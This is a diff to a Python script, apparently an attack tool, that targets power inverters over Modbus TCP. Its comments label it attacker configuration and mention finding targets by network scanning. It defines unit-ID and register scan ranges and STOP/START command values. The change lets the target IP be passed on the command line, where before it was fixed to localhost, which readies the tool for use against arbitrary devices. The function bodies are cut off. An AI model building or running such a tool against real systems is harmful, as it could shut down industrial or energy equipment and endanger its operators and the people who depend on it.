@@ -1,11 +1,11 @@
 import time
+import sys
 from pymodbus.client import ModbusTcpClient
 
 # --- Attacker Configuration ---
 # Target details (attacker would find this via network scanning, e.g., Nmap)
-INVERTER_IP = "127.0.0.1"
+INVERTER_IP = sys.argv[1] if len(sys.argv) > 1 else "127.0.0.1"
 INVERTER_PORT = 502
-
 
 # Attack parameters
 UNIT_ID_SCAN_RANGE = range(0, 5)  # Range of Unit IDs to check
@@ -13,7 +13,6 @@ REGISTER_SCAN_RANGE = range(0, 50) # Range of Holding Registers to scan
 STOP_COMMAND = 0  # Common command value for 'STOP' or 'OFF'
 START_COMMAND = 1  # Common command value for 'START' or 'ON'
 STATUS_MAP = {0: "OFF", 1: "STARTING", 2: "RUNNING", 3: "FAULT"}
-
 
 def find_unit_id(client):
     """
